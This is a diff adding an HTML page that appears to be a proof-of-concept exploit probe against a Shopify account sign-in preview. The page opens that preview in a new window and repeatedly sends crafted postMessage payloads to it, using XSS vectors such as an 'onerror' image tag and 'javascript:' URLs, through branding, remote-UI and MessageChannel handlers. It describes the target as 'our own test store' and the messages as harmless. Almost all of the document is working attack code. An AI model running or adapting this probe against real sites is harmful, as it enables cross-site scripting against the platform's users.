@@ -1,0 +1,19 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset=utf-8><title>Intent 8506: message test, own store only</title>
+<p>Opens the sign-in preview of our own test store xenoids-sh4-c and sends it harmless test messages.</p>
+<button id=b>Open</button><pre id=o></pre><script>
+const X="alert(document.domain)",J="javascript:"+X,H="<img src=x onerror="+X+">";
+const vals=["zq8506control",H,J,"https://example.com/zq8506.png"];
+const got=[];addEventListener("message",e=>{got.push([e.origin,JSON.stringify(e.data)]);o.textContent=JSON.stringify(got,null,1)});
+function msgs(){const m=["remote-ui::ready"];let n=1;
+for(const v of vals){
+ m.push([0,["c"+n,"initialize",[v]]],[0,["d"+n,"mutate",[[[0,"~",{id:"zq"+n,type:1,element:"BrandingSetting",properties:{id:"customizations.header.logo.image",value:{url:v}},attributes:{},children:[]},0]]]]]);
+ m.push([1,[v,null,{activeInspector:{select:null}}]]);
+ m.push({type:"sign-in-branding",id:n,branding:{checkout_branding_settings:{id:v,customizations:{header:{logo:{image:v,src:v}}},designSystem:{}}}});
+ n++}
+return m}
+b.onclick=()=>{const w=window.open("https://xenoids-sh4-c.account.myshopify.com/authentication/sim?"+location.hash.slice(1),"zq8506");
+window.n=0;const t=setInterval(()=>{for(const m of msgs())w.postMessage(m,"*");
+ for(const type of ["shopify:dev-canvas:connect","shopify:checkout-editor:mixed-signals:port"])for(const protocol of [1,2,"1","v1","mixed_signals_v1"]){const c=new MessageChannel;c.port1.onmessage=e=>got.push(["PORT",JSON.stringify(e.data)]);w.postMessage({type,version:1,protocol,url:J},"*",[c.port2])}
+ if(++window.n>12)clearInterval(t)},1000)}
+</script>
